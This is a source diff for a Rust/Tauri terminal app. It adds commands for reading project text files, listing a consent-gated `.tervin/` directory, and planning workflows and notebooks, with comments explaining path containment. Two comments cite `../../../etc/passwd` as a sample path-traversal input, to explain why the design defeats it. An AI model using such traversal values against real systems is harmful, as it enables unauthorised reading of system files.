@@ -31,6 +31,11 @@
 //!   outside the project. A symlinked directory that leaves the project is refused
 //!   with the destination named, which is a real behaviour change: the tree used to
 //!   follow it.
+//! - [`fs_read_text`] — the markdown viewer. Same helper as the explorer above and
+//!   deliberately not a second rule: it is handed paths that listing produced, and
+//!   two containments for one tree would be two answers to the same question. A
+//!   symlink resolving outside the project is refused with the destination named,
+//!   which is the case worth stating — `docs/notes.md` can point anywhere.
 //! - [`git_status`] — its optional `path` chooses which directory git is asked
 //!   about, and git does not bound that the way it bounds a pathspec: pointed at
 //!   another repository it reports that repository in full. Only the requested
@@ -74,6 +79,27 @@
 //!   snapshot whose entries are paths *relative to* the project root, produced by the
 //!   index walk. The command touches the filesystem not at all, so the index root is
 //!   the bound and a `..` matches nothing rather than escaping.
+//! - [`workflow_plan`] — `path` is matched against the listing `.tervin/` discovery just
+//!   produced, and nothing is ever joined onto it. A path naming a file that is not one
+//!   of the workflows found is refused by name, so `../../../etc/passwd` is not a
+//!   traversal to catch: it is simply not in the list. What the command then reads is a
+//!   file discovery already read.
+//! - [`notebook_open`] and [`notebook_plan`] — the same rule and the same reason: `path`
+//!   is the handle discovery produced for one of the notebooks it found, matched against
+//!   that listing and never joined. A path it does not hold is refused; a file that *is*
+//!   in `.tervin/notebooks/` and could not be read comes back with the sentence saying
+//!   why, rather than as "no such notebook" about a file the user can see.
+//! - [`workflow_export`] and [`notebook_export`] — their `path` is the same handle under
+//!   the same rule, matched against the listing and never joined. Their `destination` is
+//!   the other half and is unconfined; it is argued for below.
+//! - [`notebook_save`] — the one path here that cannot be matched against a listing,
+//!   because a notebook saved for the first time is in none. So it is checked
+//!   syntactically instead, by [`notebook_file`]: first component `notebooks`, at most
+//!   four components, every component letters, digits, `.`, `-` or `_` and never
+//!   starting with a dot, and a `.md` at the end. `..` is not a case to catch under that
+//!   rule — it starts with a dot — and no component can hold a separator to escape with.
+//!   It is deliberately not [`confined_to_project`], which canonicalises and therefore
+//!   needs the file to already exist.
 //! - [`thread_start`] and [`thread_send`] attachments — an `Attachment::File` becomes
 //!   the line "Relevant file: <path>" in the prompt. Tervin does not open it. Naming
 //!   a path to an agent that can already read the filesystem is not Tervin reading
@@ -92,6 +118,10 @@
 //!   in the settings table and, on the way back out, copied into a launch spec
 //!   exactly as above. It is refused outright for the kinds that would ignore it,
 //!   which is a check about honesty rather than about containment.
+//! - [`remote_integration_plan`] — its `destination` is not a path: it is `Ssh` or
+//!   `Container`, which decides whether the far side's shell starts as a login shell.
+//!   It is named here because the audit scans parameters by name and `destination` is
+//!   now one of them, which is the price of catching an export that took only one.
 //! - [`scrollback_save`] — `cwd` is stored as a column.
 //! - [`forget_directory`] — deletes the row with that key.
 //! - [`recent_directories`] — takes a query, not a path. It does stat the paths it
@@ -140,6 +170,14 @@
 //!   the path would be — see [`read_theme_file`]. Its sibling [`theme_export`] takes no
 //!   path at all: the directory is Tervin's own and the file name is the theme's id,
 //!   which must be a file name before anything is written.
+//! - [`workflow_export`] and [`notebook_export`] — `destination` is where the user chose
+//!   to put a file in the save dialog, which is anywhere they keep files; an export that
+//!   could only write inside the project is not an export. Unlike [`theme_import`] this
+//!   one *writes*, so the bound is on the other side: the contents are never the
+//!   caller's. Both commands write a document `.tervin/` already holds, so the most this
+//!   route can do is put a file the user can already read somewhere else on their own
+//!   disk. It creates no directories and refuses a relative path, a directory, and
+//!   anything the filesystem refused — see [`write_export`].
 
 use crate::state::{AppState, PaneState, ThreadRuntime, ThreadWorktree};
 use agent_runtime::runtime::{Attachment, LaunchConfig};
@@ -3730,6 +3768,98 @@ pub fn list_project_directory(
     Ok(entries)
 }
 
+/// One text file, read whole.
+#[derive(Debug, Serialize)]
+pub struct TextFile {
+    /// Where the read actually went, after symlinks. The requested path is the
+    /// caller's; this is the one the bytes came out of, and they differ whenever a
+    /// link is involved.
+    pub path: String,
+    pub bytes: u64,
+    pub text: String,
+}
+
+/// The largest file [`fs_read_text`] will read.
+///
+/// The largest markdown document in this repository is `docs/MANUAL-TEST.md` at about
+/// 120 KB, so a mebibyte is eight times the biggest real case and still small enough
+/// that a file chosen by mistake — a core dump, a minified bundle, a recording — is
+/// refused by its size before any of it is read into memory. Over-cap is a refusal
+/// naming both numbers rather than a truncation: half a document rendered as a
+/// document is the kind of quietly incomplete answer this codebase does not give.
+const MAX_TEXT_FILE: u64 = 1024 * 1024;
+
+/// Read one text file out of the open project, for the markdown viewer.
+///
+/// Confined by exactly the helper [`fs_list_dir`] uses, and deliberately not by a
+/// second rule of its own: the explorer hands this a path a listing produced, so the
+/// two commands are asked about the same tree and a containment they disagreed about
+/// would be a containment nobody could reason about.
+///
+/// It is a viewer's read and nothing more. There is no write route here, no execution
+/// route, and the bytes go to the UI as a string — a file that is not UTF-8 is refused
+/// rather than lossily converted, because a viewer that renders `<?>` where a byte was
+/// is claiming to have read something it did not.
+#[tauri::command]
+pub async fn fs_read_text(state: State<'_, Arc<AppState>>, path: String) -> Result<TextFile> {
+    let root = state.project_root();
+    let worktrees = state.worktree_roots();
+    blocking(move || read_project_text(path, &root, &worktrees)).await
+}
+
+/// All of [`fs_read_text`] but the state lookup, so a test drives what the command
+/// runs rather than a second copy of it.
+pub fn read_project_text(
+    requested: String,
+    project_root: &Path,
+    thread_worktrees: &[PathBuf],
+) -> Result<TextFile> {
+    let target = confined_to_project(Some(requested), project_root, thread_worktrees)?;
+
+    let meta = std::fs::metadata(&target)
+        .map_err(|e| CommandError::new("no_such_path", format!("{}: {e}", target.display())))?;
+    if !meta.is_file() {
+        return Err(CommandError::new(
+            "not_a_file",
+            format!("{} is not a file.", target.display()),
+        ));
+    }
+    if meta.len() > MAX_TEXT_FILE {
+        return Err(CommandError::new(
+            "file_too_large",
+            format!(
+                "{} is {} bytes; this reads at most {} and will not show part of a file as though it were the whole of it.",
+                target.display(),
+                meta.len(),
+                MAX_TEXT_FILE
+            ),
+        ));
+    }
+
+    let bytes = std::fs::read(&target)
+        .map_err(|e| CommandError::new("read_failed", format!("{}: {e}", target.display())))?;
+    let bytes_read = bytes.len() as u64;
+    let text = String::from_utf8(bytes).map_err(|e| {
+        CommandError::new(
+            "not_text",
+            format!(
+                "{} is not UTF-8 text — the first byte that is not runs at offset {}.",
+                target.display(),
+                e.utf8_error().valid_up_to()
+            ),
+        )
+    })?;
+
+    Ok(TextFile {
+        // The length of what was read, not the length `metadata` reported: a file
+        // being appended to between the two would make the second a claim about
+        // bytes this answer does not contain.
+        bytes: bytes_read,
+        path: target.display().to_string(),
+        text,
+    })
+}
+
 /// What the index currently holds, for the settings pane.
 #[derive(Debug, Serialize)]
 pub struct IndexStatus {
@@ -4013,6 +4143,1474 @@ pub fn set_project_root(state: State<'_, Arc<AppState>>, path: String) -> Result
     }
 
     Ok(path.display().to_string())
+}
+
+// ============================================================ the project's .tervin/
+
+/// One command line a file in `.tervin/` would run, with the name its author gave it.
+///
+/// Carried to the UI in full, unrendered and unquoted. Consent to a committed directory
+/// is consent to command lines, and a listing that summarised them — "3 steps" — would
+/// be asking the user to approve a number.
+#[derive(Debug, Serialize)]
+pub struct WorkspaceCommand {
+    /// A workflow step's title, or a saved command's name. Absent where the file gives
+    /// none, which is common and not a defect.
+    pub name: Option<String>,
+    pub command: String,
+}
+
+/// One file `.tervin/` holds, as a listing needs it.
+///
+/// Flattened from [`block_engine::Found`] rather than passed through. Discovery models
+/// each kind as its own document, which serialises as an externally tagged union and
+/// would put a second reading of that shape in TypeScript; what a listing needs from
+/// every kind is the same handful of things.
+#[derive(Debug, Serialize)]
+pub struct WorkspaceEntry {
+    /// Relative to `.tervin/`, which is how the file is named in the repository and in
+    /// the pull request that added it.
+    pub path: String,
+    pub member: block_engine::Member,
+    pub name: String,
+    pub description: Option<String>,
+    /// Empty only for a member that carries no commands at all, which is a layout: it
+    /// arranges panes and starts nothing. A notebook's cells are here like a workflow's
+    /// steps, because they are the same thing — a line that will reach a prompt.
+    pub commands: Vec<WorkspaceCommand>,
+    /// How many panes a launch configuration would open. `None` for everything else.
+    pub panes: Option<usize>,
+    pub bytes: u64,
+}
+
+/// A file in `.tervin/` that could not be used, and the sentence saying why.
+///
+/// The sentence comes from `block-engine` rather than being rebuilt here, so the words
+/// a user reads about a broken file are written once. Shown rather than hidden, for the
+/// reason the MCP row in `ProjectInstructions` is: a runtime that silently ignores its
+/// own broken config leaves the author of that config with nothing to go on.
+#[derive(Debug, Serialize)]
+pub struct WorkspaceProblem {
+    pub path: String,
+    pub member: block_engine::Member,
+    pub sentence: String,
+}
+
+/// What the open project's `.tervin/` holds, and what the user has said about it.
+#[derive(Debug, Serialize)]
+pub struct WorkspaceDirectory {
+    /// The project this describes, abbreviated for display, so a listing can never be
+    /// ambiguous about which directory it is about.
+    pub project_root: String,
+    /// False when the project has no `.tervin/` at all, which reads differently from an
+    /// empty one and is a different thing to say.
+    pub present: bool,
+    pub entries: Vec<WorkspaceEntry>,
+    pub problems: Vec<WorkspaceProblem>,
+    /// True when discovery stopped at one of its caps, so the lists are partial.
+    pub truncated: bool,
+    /// Every command line the directory holds. The number a consent decision needs:
+    /// "12 commands across 4 workflows" is answerable and "some workflows" is not.
+    pub command_count: usize,
+    pub consent: crate::state::Consent,
+    /// The fingerprint the listing was read at, handed back with an answer so the
+    /// answer cannot land on bytes that arrived after it was read. See
+    /// [`workspace_dir_consent`].
+    pub digest: String,
+}
+
+/// Read `.tervin/` and pair it with the answer that stands for this project.
+fn workspace_view(store: &block_engine::Store, root: &Path) -> WorkspaceDirectory {
+    let found = block_engine::workspace_dir::discover(root);
+    let consent = crate::state::read_consent(store, root, &found.digest);
+    let relative = |path: &Path| {
+        path.strip_prefix(&found.root)
+            .unwrap_or(path)
+            .display()
+            .to_string()
+    };
+
+    WorkspaceDirectory {
+        project_root: tervin_core::paths::abbreviate(root),
+        present: found.present,
+        command_count: found.command_count(),
+        entries: found
+            .entries
+            .iter()
+            .map(|e| {
+                let (description, commands, panes) = match &e.document {
+                    block_engine::Document::Workflow(w) => (
+                        w.description.clone(),
+                        w.steps
+                            .iter()
+                            .map(|s| WorkspaceCommand {
+                                name: s.name.clone(),
+                                command: s.command.clone(),
+                            })
+                            .collect(),
+                        None,
+                    ),
+                    block_engine::Document::Commands(cs) => (
+                        None,
+                        cs.iter()
+                            .map(|c| WorkspaceCommand {
+                                name: Some(c.name.clone()),
+                                command: c.template.clone(),
+                            })
+                            .collect(),
+                        None,
+                    ),
+                    block_engine::Document::Layout(l) => (None, Vec::new(), Some(l.panes)),
+                    // A notebook's cells are command lines, and consent to `.tervin/` is
+                    // consent to command lines. Listing it as a title and a byte count
+                    // would be asking someone to enable commands they were never shown.
+                    block_engine::Document::Notebook(n) => (
+                        None,
+                        n.cells()
+                            .map(|c| WorkspaceCommand {
+                                name: None,
+                                command: c.command.clone(),
+                            })
+                            .collect(),
+                        None,
+                    ),
+                };
+                WorkspaceEntry {
+                    path: relative(&e.path),
+                    member: e.member,
+                    name: e.name.clone(),
+                    description,
+                    commands,
+                    panes,
+                    bytes: e.bytes,
+                }
+            })
+            .collect(),
+        problems: found
+            .problems
+            .iter()
+            .map(|p| WorkspaceProblem {
+                path: relative(&p.path),
+                member: p.member,
+                sentence: p.sentence(),
+            })
+            .collect(),
+        truncated: found.truncated,
+        consent,
+        digest: found.digest,
+    }
+}
+
+/// List what the open project's `.tervin/` contains.
+///
+/// Reading, and only reading. `.tervin/` arrives with `git clone` and every file in it
+/// is a command line, so opening a project has to be able to say what is there without
+/// any of it running — which is a property of the route rather than a promise: discovery
+/// starts no process and this command adds none, and `block-engine`'s
+/// `no_route_here_writes_or_runs_anything` fails the build if that changes.
+#[tauri::command]
+pub async fn workspace_dir(state: State<'_, Arc<AppState>>) -> Result<WorkspaceDirectory> {
+    let root = state.project_root();
+    let store = state.store.clone();
+    // A directory walk and a database read, so off the UI thread.
+    blocking(move || Ok(workspace_view(&store, &root))).await
+}
+
+/// Record, or withdraw, the user's answer about this project's `.tervin/`.
+///
+/// `digest` is the fingerprint the listing carried when it was shown, and granting is
+/// refused if the directory has changed since. Without that check, a file rewritten
+/// between the listing being drawn and the button being pressed would be approved by a
+/// click that was about different text — the same inheritance the digest exists to stop,
+/// through a narrower window.
+///
+/// Withdrawing takes no such check: taking an answer back is safe whatever the files say.
+///
+/// What consent enables is [`workflow_plan`], which is the only route by which a line
+/// out of `.tervin/` becomes a line the UI will submit. It enables nothing on its own:
+/// a workflow is still started by hand, and every step of it still goes to Tervin Rules.
+#[tauri::command]
+pub async fn workspace_dir_consent(
+    state: State<'_, Arc<AppState>>,
+    granted: bool,
+    digest: String,
+) -> Result<WorkspaceDirectory> {
+    let root = state.project_root();
+    let store = state.store.clone();
+    blocking(move || {
+        if granted {
+            let found = block_engine::workspace_dir::discover(&root);
+            if found.digest != digest {
+                return Err(CommandError::new(
+                    "workspace_changed",
+                    ".tervin/ changed while you were reading it. Nothing was enabled; \
+                     the listing has been re-read so you can look at what is there now.",
+                ));
+            }
+            crate::state::record_consent(&store, &root, &found.digest)?;
+        } else {
+            crate::state::forget_consent(&store, &root)?;
+        }
+        Ok(workspace_view(&store, &root))
+    })
+    .await
+}
+
+// ============================================================ workflows
+
+/// One workflow the project committed, as the surface that offers it needs it.
+///
+/// Flattened from [`block_engine::Workflow`] rather than passed through, for the reason
+/// [`WorkspaceEntry`] gives: a listing needs a handful of fields, and shipping the
+/// parsed document would put a second reading of its shape in TypeScript.
+///
+/// `unused_arguments` and `unrecognised` are carried rather than dropped. Both are the
+/// author's problem to fix and nothing else in the product would ever tell them: an
+/// argument no command mentions is a typo with a carefully written default, and a
+/// top-level key this version does not act on is a Warp field Tervin ignores.
+#[derive(Debug, Serialize)]
+pub struct WorkflowView {
+    /// Relative to `.tervin/`, which is both how the repository names the file and the
+    /// handle [`workflow_plan`] takes. Unique within a listing, so it is the id.
+    pub path: String,
+    pub name: String,
+    pub description: Option<String>,
+    pub tags: Vec<String>,
+    /// Which of the two forms the file is written in. Shown rather than smoothed over:
+    /// a Warp file is one command, and a `steps:` file is a sequence that halts.
+    pub format: block_engine::workflow::Format,
+    pub steps: Vec<WorkspaceCommand>,
+    /// The holes, in the order the commands first mention them.
+    pub parameters: Vec<block_engine::WorkflowParameter>,
+    pub unused_arguments: Vec<String>,
+    pub unrecognised: Vec<String>,
+    /// Where the file says it came from. Shown, never fetched.
+    pub source_url: Option<String>,
+    /// Shells the author says the commands are valid for; empty means any, which is
+    /// what Warp's format means by an empty list.
+    pub shells: Vec<String>,
+    pub bytes: u64,
+}
+
+/// Every workflow in the open project's `.tervin/`, with the answer that stands for it.
+#[derive(Debug, Serialize)]
+pub struct WorkflowList {
+    pub project_root: String,
+    /// False when the project has no `.tervin/` at all, which is not an empty one.
+    pub present: bool,
+    pub workflows: Vec<WorkflowView>,
+    /// Workflow files that could not be read, with `block-engine`'s own sentence. Beside
+    /// the list rather than instead of it: nine good workflows and one broken one is a
+    /// listing of nine and a sentence about the tenth.
+    pub problems: Vec<WorkspaceProblem>,
+    /// True when discovery stopped at one of its caps, so the list is partial.
+    pub truncated: bool,
+    pub consent: crate::state::Consent,
+    pub digest: String,
+}
+
+/// A workflow with its holes filled: the exact lines a run would submit.
+#[derive(Debug, Serialize)]
+pub struct WorkflowPlan {
+    pub path: String,
+    pub name: String,
+    pub format: block_engine::workflow::Format,
+    pub steps: Vec<block_engine::workflow::FilledStep>,
+    /// Every hole still standing anywhere in the plan, each named once.
+    ///
+    /// Not an error. `saved::render` leaves an unfilled hole visible so the command
+    /// fails at the prompt rather than running with an argument missing, and this is
+    /// what lets the surface say so before rather than after.
+    pub unfilled: Vec<String>,
+    /// The fingerprint `.tervin/` had when these lines were produced.
+    pub digest: String,
+}
+
+/// List the workflows this project committed.
+#[tauri::command]
+pub async fn workflows(state: State<'_, Arc<AppState>>) -> Result<WorkflowList> {
+    let root = state.project_root();
+    let store = state.store.clone();
+    // A directory walk and a database read, so off the UI thread.
+    blocking(move || Ok(workflow_list(&store, &root))).await
+}
+
+/// Read `.tervin/` and describe the workflows in it.
+fn workflow_list(store: &block_engine::Store, root: &Path) -> WorkflowList {
+    let found = block_engine::workspace_dir::discover(root);
+    let consent = crate::state::read_consent(store, root, &found.digest);
+    let relative = |path: &Path| {
+        path.strip_prefix(&found.root)
+            .unwrap_or(path)
+            .display()
+            .to_string()
+    };
+
+    WorkflowList {
+        project_root: tervin_core::paths::abbreviate(root),
+        present: found.present,
+        workflows: found
+            .entries
+            .iter()
+            .filter_map(|e| {
+                let block_engine::Document::Workflow(w) = &e.document else {
+                    return None;
+                };
+                Some(WorkflowView {
+                    path: relative(&e.path),
+                    name: w.name.clone(),
+                    description: w.description.clone(),
+                    tags: w.tags.clone(),
+                    format: w.format,
+                    steps: w
+                        .steps
+                        .iter()
+                        .map(|s| WorkspaceCommand {
+                            name: s.name.clone(),
+                            command: s.command.clone(),
+                        })
+                        .collect(),
+                    parameters: w.parameters.clone(),
+                    unused_arguments: w.unused_arguments.clone(),
+                    unrecognised: w.unrecognised.clone(),
+                    source_url: w.source_url.clone(),
+                    shells: w.shells.clone(),
+                    bytes: e.bytes,
+                })
+            })
+            .collect(),
+        problems: found
+            .problems
+            .iter()
+            .filter(|p| p.member == block_engine::Member::Workflow)
+            .map(|p| WorkspaceProblem {
+                path: relative(&p.path),
+                member: p.member,
+                sentence: p.sentence(),
+            })
+            .collect(),
+        truncated: found.truncated,
+        consent,
+        digest: found.digest,
+    }
+}
+
+/// Fill a workflow's holes and return the lines a run would submit.
+///
+/// This is the gate on `.tervin/`, and it is the only route by which a committed file
+/// becomes text the UI will put at a prompt. It refuses unless an answer is on record
+/// for the directory *as it is now* — a `git pull` that rewrote a workflow leaves the
+/// stored digest not matching, which reads as [`crate::state::Consent::Stale`] and is
+/// refused exactly like never having been asked.
+///
+/// What this is not: containment of a hostile webview, which can call `pty_write`
+/// directly and does not need a workflow to do it. What it removes is a path where the
+/// contents of a directory that arrived with `git clone` reach a shell without anyone
+/// having read them.
+///
+/// Nothing here runs. The rendered lines go back to the caller, which shows them, and
+/// each one then goes through Tervin Rules on its way to the pane.
+#[tauri::command]
+pub async fn workflow_plan(
+    state: State<'_, Arc<AppState>>,
+    path: String,
+    values: Vec<(String, String)>,
+) -> Result<WorkflowPlan> {
+    let root = state.project_root();
+    let store = state.store.clone();
+    blocking(move || plan_workflow(&store, &root, &path, &values)).await
+}
+
+/// [`workflow_plan`] without the Tauri wrapper, so tests drive real files and a real
+/// database rather than an `AppState`.
+fn plan_workflow(
+    store: &block_engine::Store,
+    root: &Path,
+    path: &str,
+    values: &[(String, String)],
+) -> Result<WorkflowPlan> {
+    let found = block_engine::workspace_dir::discover(root);
+    let consent = crate::state::read_consent(store, root, &found.digest);
+    match consent {
+        crate::state::Consent::Given { .. } => {}
+        crate::state::Consent::Stale { .. } => {
+            return Err(CommandError::new(
+                "workspace_not_enabled",
+                "This project's .tervin/ has changed since it was enabled, so the answer \
+                 given then does not cover these commands. Open “Project directory” in \
+                 the command palette to read what is there now.",
+            ));
+        }
+        crate::state::Consent::Unasked => {
+            return Err(CommandError::new(
+                "workspace_not_enabled",
+                "This project's .tervin/ is not enabled. Open “Project directory” in the \
+                 command palette to read the command lines it holds, and enable them there.",
+            ));
+        }
+    }
+
+    // Matched against what discovery found, never joined onto the filesystem. A path
+    // this listing does not contain is not a traversal to catch — it is a file this
+    // command has no reason to open.
+    let entry = workflow_in(&found, path)?;
+
+    let block_engine::Document::Workflow(workflow) = &entry.document else {
+        // `Workspace::of` filters on the member, and the member is decided by which
+        // directory the file was read from, so this is unreachable rather than
+        // defensive. Named rather than unwrapped, because `panic = "abort"` in release
+        // means the alternative costs the window.
+        return Err(CommandError::new(
+            "no_such_workflow",
+            format!("{path} is in .tervin/workflows/ and is not a workflow."),
+        ));
+    };
+
+    let steps = block_engine::workflow::fill(workflow, values);
+    let mut unfilled: Vec<String> = Vec::new();
+    for step in &steps {
+        for name in &step.unfilled {
+            if !unfilled.contains(name) {
+                unfilled.push(name.clone());
+            }
+        }
+    }
+
+    Ok(WorkflowPlan {
+        path: path.to_string(),
+        name: workflow.name.clone(),
+        format: workflow.format,
+        steps,
+        unfilled,
+        digest: found.digest,
+    })
+}
+
+// ============================================================ notebooks
+
+/// One notebook in `.tervin/notebooks/`, as a listing needs it.
+#[derive(Debug, Serialize)]
+pub struct NotebookEntry {
+    /// Relative to `.tervin/`, which is how the repository names the file and the handle
+    /// every other notebook command takes.
+    pub path: String,
+    /// The document's first heading, or its file name where it has no heading.
+    pub name: String,
+    /// How many runnable cells it holds. Command lines, and named as such in the
+    /// interface: a row saying "3 cells" is a row about three commands.
+    pub cells: usize,
+    /// How many runs the file records a reference to.
+    pub runs: usize,
+    pub bytes: u64,
+}
+
+/// Every notebook the open project committed, with the answer that stands for it.
+#[derive(Debug, Serialize)]
+pub struct NotebookList {
+    pub project_root: String,
+    /// False when the project has no `.tervin/` at all, which is not an empty one.
+    pub present: bool,
+    pub notebooks: Vec<NotebookEntry>,
+    /// Notebook files that could not be read at all — too large, or not text. A
+    /// notebook that is *malformed* is not here: every markdown file is a document, and
+    /// what could not be read inside one travels with it as [`NotebookView::problems`].
+    pub problems: Vec<WorkspaceProblem>,
+    pub truncated: bool,
+    pub consent: crate::state::Consent,
+    pub digest: String,
+}
+
+/// How much of a prior run's output a notebook shows before being asked for more.
+///
+/// The same 2,000 characters a Block summary carries, deliberately: this is the same
+/// question — "what did it print?" — asked from a different surface, and two different
+/// answers to it would read as two different runs. The whole of it is one `block_output`
+/// away, which is why this can be a preview rather than a truncation nobody can undo.
+const RUN_PREVIEW_CHARS: usize = 2000;
+
+/// What a run reference in a notebook resolves to.
+///
+/// The split is the honest part of this slice. A reference names a Block; the Block is
+/// the authority on what happened, and where it is still in the history store everything
+/// shown comes from it. Where it is not, everything shown is a claim the *file* makes,
+/// and the two must not be presented in the same words.
+#[derive(Debug, Serialize)]
+#[serde(tag = "kind", rename_all = "snake_case")]
+pub enum RunEvidence {
+    /// The Block is in this machine's history. Every field here is the Block's own.
+    Block {
+        block_id: String,
+        command: String,
+        status: block_engine::BlockStatus,
+        exit_code: Option<i32>,
+        started_at: String,
+        duration_ms: Option<u64>,
+        /// The head of what it printed, escape sequences already removed.
+        preview: String,
+        /// Everything it printed, in bytes. Beside the preview so "there is more" is a
+        /// number rather than an ellipsis.
+        output_bytes: u64,
+        /// True when `preview` is not the whole of it.
+        preview_truncated: bool,
+    },
+    /// No Block with that id is in this machine's history.
+    ///
+    /// Deliberately not called "aged out". Retention is one reason the id resolves to
+    /// nothing and the other is that the run happened somewhere else — a notebook is
+    /// committed, so a reference can arrive with a pull from a machine this one has
+    /// never seen. Tervin cannot tell those apart, and picking one would be inventing
+    /// the more comfortable half of an answer.
+    ///
+    /// Every field below is what the file says, not what was observed here.
+    Unresolved {
+        block_id: String,
+        command: String,
+        status: Option<String>,
+        exit_code: Option<i32>,
+        at: Option<String>,
+    },
+}
+
+/// One cell, with what is known about running it.
+#[derive(Debug, Serialize)]
+pub struct NotebookCellView {
+    /// Position among the cells, counting from zero. The handle [`notebook_plan`] takes,
+    /// because a cell has no name and its command is not unique — a notebook that runs
+    /// `make test` twice has two cells that are the same string.
+    pub index: usize,
+    /// The fence's info string, carried so a document saved from this view writes the
+    /// file back as it was.
+    pub info: String,
+    pub command: String,
+    /// The references the file holds, which is what a save writes back.
+    pub runs: Vec<block_engine::notebook::RunRef>,
+    /// What each of those references resolves to now, in the same order.
+    pub evidence: Vec<RunEvidence>,
+}
+
+/// One part of a notebook as the panel draws it.
+#[derive(Debug, Serialize)]
+#[serde(tag = "kind", rename_all = "snake_case")]
+pub enum NotebookSegmentView {
+    Prose { text: String },
+    Cell(NotebookCellView),
+}
+
+/// One notebook, read and resolved.
+///
+/// This is the document *and* what is known about it: a caller saves by handing the
+/// segments back, and the display-only fields on a cell are ignored on the way in. One
+/// shape rather than two means a panel cannot save a document that differs from the one
+/// it was showing.
+#[derive(Debug, Serialize)]
+pub struct NotebookView {
+    pub path: String,
+    /// The document's first heading, where it has one.
+    pub title: Option<String>,
+    pub segments: Vec<NotebookSegmentView>,
+    /// Parts of the file that could not be read as a cell or a reference, with the line
+    /// each starts on. Carried rather than swallowed: the file is committed, so somebody
+    /// hand-edited the line and is the reader of this.
+    pub problems: Vec<block_engine::notebook::Problem>,
+    pub bytes: u64,
+    pub consent: crate::state::Consent,
+    pub digest: String,
+    /// References dropped by [`block_engine::notebook::MAX_RUNS_PER_CELL`] on the write
+    /// that produced this view. Zero everywhere else.
+    pub runs_dropped: usize,
+}
+
+/// The exact line running one cell would submit.
+#[derive(Debug, Serialize)]
+pub struct NotebookPlan {
+    pub path: String,
+    pub cell: usize,
+    /// What to call the run in a sentence about it.
+    pub name: String,
+    /// The command as the file has it *now*, which is the point of asking: a notebook
+    /// edited since it was opened must not run the text that was on screen.
+    pub command: String,
+    pub digest: String,
+}
+
+/// List the notebooks this project committed.
+#[tauri::command]
+pub async fn notebooks(state: State<'_, Arc<AppState>>) -> Result<NotebookList> {
+    let root = state.project_root();
+    let store = state.store.clone();
+    // A directory walk and a database read, so off the UI thread.
+    blocking(move || Ok(notebook_list(&store, &root))).await
+}
+
+/// Read `.tervin/` and describe the notebooks in it.
+fn notebook_list(store: &block_engine::Store, root: &Path) -> NotebookList {
+    let found = block_engine::workspace_dir::discover(root);
+    let consent = crate::state::read_consent(store, root, &found.digest);
+    let relative = |path: &Path| {
+        path.strip_prefix(&found.root)
+            .unwrap_or(path)
+            .display()
+            .to_string()
+    };
+
+    NotebookList {
+        project_root: tervin_core::paths::abbreviate(root),
+        present: found.present,
+        notebooks: found
+            .entries
+            .iter()
+            .filter_map(|e| {
+                let block_engine::Document::Notebook(notebook) = &e.document else {
+                    return None;
+                };
+                Some(NotebookEntry {
+                    path: relative(&e.path),
+                    name: e.name.clone(),
+                    cells: notebook.cell_count(),
+                    runs: notebook.run_count(),
+                    bytes: e.bytes,
+                })
+            })
+            .collect(),
+        problems: found
+            .problems
+            .iter()
+            .filter(|p| p.member == block_engine::Member::Notebook)
+            .map(|p| WorkspaceProblem {
+                path: relative(&p.path),
+                member: p.member,
+                sentence: p.sentence(),
+            })
+            .collect(),
+        truncated: found.truncated,
+        consent,
+        digest: found.digest,
+    }
+}
+
+/// Open one notebook: the document, and what its recorded runs resolve to now.
+///
+/// Not gated on consent, and that is the line this draws: reading a document is reading,
+/// exactly as [`fs_read_text`] reads any file in the project. What consent gates is
+/// [`notebook_plan`], which is the only route by which a cell becomes a line the UI will
+/// submit — so a notebook that arrived with a clone can be read in full and run by
+/// nobody.
+#[tauri::command]
+pub async fn notebook_open(state: State<'_, Arc<AppState>>, path: String) -> Result<NotebookView> {
+    let root = state.project_root();
+    let store = state.store.clone();
+    blocking(move || open_notebook(&store, &root, &path)).await
+}
+
+/// [`notebook_open`] without the Tauri wrapper, so tests drive real files and a real
+/// database rather than an `AppState`.
+fn open_notebook(store: &block_engine::Store, root: &Path, path: &str) -> Result<NotebookView> {
+    let found = block_engine::workspace_dir::discover(root);
+    let consent = crate::state::read_consent(store, root, &found.digest);
+    let entry = notebook_in(&found, path)?;
+    let block_engine::Document::Notebook(notebook) = &entry.document else {
+        // `Workspace::of` filters on the member and the member is decided by which
+        // directory the file was read from, so this is unreachable rather than
+        // defensive. Named rather than unwrapped: `panic = "abort"` in release means the
+        // alternative costs the window.
+        return Err(CommandError::new(
+            "no_such_notebook",
+            format!("{path} is in .tervin/notebooks/ and is not a notebook."),
+        ));
+    };
+
+    Ok(view_of_notebook(
+        store,
+        path,
+        notebook,
+        entry.bytes,
+        consent,
+        found.digest.clone(),
+        0,
+    ))
+}
+
+/// The entry a notebook handle names, or the reason there is none.
+///
+/// Matched against the listing discovery just produced and never joined onto the
+/// filesystem, which is [`workflow_plan`]'s rule and the reason `../../../etc/passwd` is
+/// not a traversal to catch here: it is simply not in the list. A file that *is* in
+/// `.tervin/notebooks/` and could not be read comes back with the sentence saying why,
+/// rather than as "no such notebook" about a file the user can see.
+fn notebook_in<'a>(
+    found: &'a block_engine::workspace_dir::Workspace,
+    path: &str,
+) -> Result<&'a block_engine::Found> {
+    let relative = |p: &Path| {
+        p.strip_prefix(&found.root)
+            .unwrap_or(p)
+            .to_string_lossy()
+            .to_string()
+    };
+    if let Some(entry) = found
+        .of(block_engine::Member::Notebook)
+        .find(|e| relative(&e.path) == path)
+    {
+        return Ok(entry);
+    }
+    if let Some(problem) = found
+        .problems
+        .iter()
+        .find(|p| p.member == block_engine::Member::Notebook && relative(&p.path) == path)
+    {
+        return Err(CommandError::new("notebook_unreadable", problem.sentence()));
+    }
+    Err(CommandError::new(
+        "no_such_notebook",
+        format!(".tervin/ has no notebook at {path}."),
+    ))
+}
+
+/// Build the panel's view of one notebook, resolving every run reference as it goes.
+#[allow(
+    clippy::too_many_arguments,
+    reason = "every argument is one field of the answer, and grouping them into a struct \
+              would put a type between the two callers and the thing they are building"
+)]
+fn view_of_notebook(
+    store: &block_engine::Store,
+    path: &str,
+    notebook: &block_engine::Notebook,
+    bytes: u64,
+    consent: crate::state::Consent,
+    digest: String,
+    runs_dropped: usize,
+) -> NotebookView {
+    let mut index = 0;
+    let segments = notebook
+        .segments
+        .iter()
+        .map(|segment| match segment {
+            block_engine::notebook::Segment::Prose { text } => {
+                NotebookSegmentView::Prose { text: text.clone() }
+            }
+            block_engine::notebook::Segment::Cell(cell) => {
+                let at = index;
+                index += 1;
+                NotebookSegmentView::Cell(NotebookCellView {
+                    index: at,
+                    info: cell.info.clone(),
+                    command: cell.command.clone(),
+                    runs: cell.runs.clone(),
+                    evidence: cell
+                        .runs
+                        .iter()
+                        .map(|run| resolve_run(store, run))
